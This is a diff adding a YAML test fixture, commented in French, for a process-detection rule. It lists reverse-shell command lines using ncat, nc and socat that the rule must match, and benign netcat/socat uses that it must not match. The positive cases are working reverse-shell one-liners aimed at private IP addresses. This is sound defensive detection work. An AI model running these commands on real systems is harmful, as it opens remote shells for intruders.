@@ -1,0 +1,10 @@
+# Chaque cas : un événement qui DOIT déclencher la règle (match) ou NE DOIT PAS (no_match).
+match:
+  - {Image: /usr/bin/ncat, CommandLine: "ncat -e /bin/bash 192.168.22.171 4444", User: www-data}
+  - {Image: /bin/nc.traditional, CommandLine: "nc.traditional 10.0.0.5 9001 -e /bin/sh", User: www-data}
+  - {Image: /usr/bin/socat, CommandLine: "socat TCP:192.168.22.171:4444 EXEC:/bin/bash", User: www-data}
+  - {Image: /usr/bin/socat, CommandLine: "socat tcp-connect:10.0.0.5:443 system:'bash -li',pty,stderr", User: bob}
+no_match:
+  - {Image: /usr/bin/nc, CommandLine: "nc -zv 10.0.0.5 22", User: admin}
+  - {Image: /usr/bin/socat, CommandLine: "socat TCP-LISTEN:8080,fork TCP:127.0.0.1:3000", User: root}
+  - {Image: /usr/bin/ncat, CommandLine: "ncat --ssl mail.example.org 465", User: admin}
